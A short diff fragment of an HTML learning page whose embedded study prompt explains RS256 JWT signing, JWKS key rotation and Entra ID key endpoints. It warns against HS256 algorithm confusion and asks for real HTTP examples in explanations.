+9. Asymmetric signing with RS256: the issuer signs with a private key and anyone verifies with the public key, published as a JWKS; the kid in the token header selects the key, and keys rotate, so verifiers cache them and refetch on an unknown kid. Verifiers can check tokens but never mint them. Pin RS256, because a verifier that lets the header switch to HS256 can be fooled by an HMAC signed with the public key (algorithm confusion). This is how Entra ID tokens work: the keys are at https://login.microsoftonline.com/{tenant}/discovery/v2.0/keys, the jwks_uri in the OpenID configuration document. This sets up OAuth + OIDC.
+
+Use real HTTP request and response examples (headers, status codes) when you explain.
+</script>
+<script src="../assets/learn-prompt.js"></script>
+</body>
+</html>
